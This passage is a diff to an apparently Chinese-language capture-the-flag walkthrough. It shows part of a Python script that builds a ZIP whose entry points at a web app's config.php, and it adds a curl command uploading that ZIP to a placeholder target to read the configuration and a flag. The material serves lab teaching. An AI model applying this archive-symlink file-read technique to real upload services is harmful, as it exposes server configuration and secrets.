@@ -46,7 +46,13 @@ with zipfile.ZipFile("resume.zip", "w", compression=zipfile.ZIP_STORED) as archi
     archive.writestr(info, "/var/www/html/shop/config.php")
 ~~~
 
-将 ZIP 上传到 Careers 页面。上传成功后，页面会返回一个位于 /uploads/ 下的文件链接。访问该链接，检查返回内容中的应用配置标记，读取第一枚 Flag。
+将 ZIP 上传到 Careers 页面：
+
+~~~
+curl -i -F 'zip_file=@resume.zip' http://TARGET_IP:8080/upload.php
+~~~
+
+上传成功后，页面会返回一个位于 /uploads/ 下的文件链接。访问该链接，检查返回内容中的应用配置标记，读取第一枚 Flag。
 
 ### 原理与漏洞根因
 
